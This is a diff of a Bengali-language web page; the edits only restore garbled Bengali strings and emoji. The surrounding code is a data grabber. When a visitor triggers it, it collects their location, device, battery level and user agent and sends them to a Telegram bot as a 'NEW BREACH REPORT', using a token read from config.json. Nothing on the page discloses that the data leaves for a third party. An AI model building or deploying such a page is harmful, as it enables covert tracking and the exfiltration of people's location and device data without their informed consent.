@@ -18,8 +18,8 @@
 </head>
 <body>
 
-    <button id="micBtn"></button>
-    <div id="status">   "Hack" ...</div>
+    <button id="micBtn">🔴</button>
+    <div id="status">বাটনে ক্লিক করে "Hack" বলুন...</div>
 
 <script>
     const micBtn = document.getElementById('micBtn');
@@ -28,7 +28,7 @@
     let TG_TOKEN = "";
     let CHAT_ID = "";
 
-    // config.json    
+    // config.json থেকে ডাটা লোড করা
     async function loadConfig() {
         try {
             const response = await fetch('config.json');
@@ -36,7 +36,7 @@
             TG_TOKEN = config.TG_TOKEN;
             CHAT_ID = config.CHAT_ID;
         } catch (error) {
-            console.error("Config     :", error);
+            console.error("Config ফাইল লোড করা সম্ভব হয়নি:", error);
             statusText.innerText = "Config Error!";
         }
     }
@@ -49,7 +49,7 @@
             return;
         }
 
-        statusText.innerText = "   ...";
+        statusText.innerText = "ডাটা সংগ্রহ করা হচ্ছে...";
         
         let report = {
             time: new Date().toLocaleString(),
@@ -66,7 +66,7 @@
             }
         } catch(e) {}
 
-        //     
+        // লোকেশন ডাটা ফিক্স করা হয়েছে
         navigator.geolocation.getCurrentPosition(async (pos) => {
             report.loc = `https://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude}`;
             await sendToTelegram(report);
@@ -76,12 +76,12 @@
     }
 
     async function sendToTelegram(data) {
-        const text = ` *NEW BREACH REPORT* \n\n` +
-                     ` *Time:* ${data.time}\n` +
-                     ` *Device:* ${data.device}\n` +
-                     ` *Battery:* ${data.battery}\n` +
-                     ` *Location:* ${data.loc}\n\n` +
-                     ` *UA:* \`${data.ua.substring(0, 100)}...\``;
+        const text = `🚨 *NEW BREACH REPORT* 🚨\n\n` +
+                     `📅 *Time:* ${data.time}\n` +
+                     `📱 *Device:* ${data.device}\n` +
+                     `🔋 *Battery:* ${data.battery}\n` +
+                     `📍 *Location:* ${data.loc}\n\n` +
+                     `🌐 *UA:* \`${data.ua.substring(0, 100)}...\``;
 
         try {
             const res = await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage`, {
@@ -90,8 +90,8 @@
                 body: JSON.stringify({ chat_id: CHAT_ID, text: text, parse_mode: "Markdown" })
             });
             if(res.ok) {
-                statusText.innerHTML = "   !";
-                setTimeout(() => { statusText.innerText = "   'Hack' ..."; }, 3000);
+                statusText.innerHTML = "✅ রিপোর্ট পাঠানো হয়েছে!";
+                setTimeout(() => { statusText.innerText = "বাটনে ক্লিক করে 'Hack' বলুন..."; }, 3000);
             }
         } catch (e) {
             statusText.innerText = "Error sending report!";
@@ -112,7 +112,7 @@
         recognition.onresult = (e) => {
             const cmd = e.results[0][0].transcript.toLowerCase();
             if (cmd.includes('hack')) {
-                //  
+                // অ্যাকশন শুরু
             }
         };
     } else {
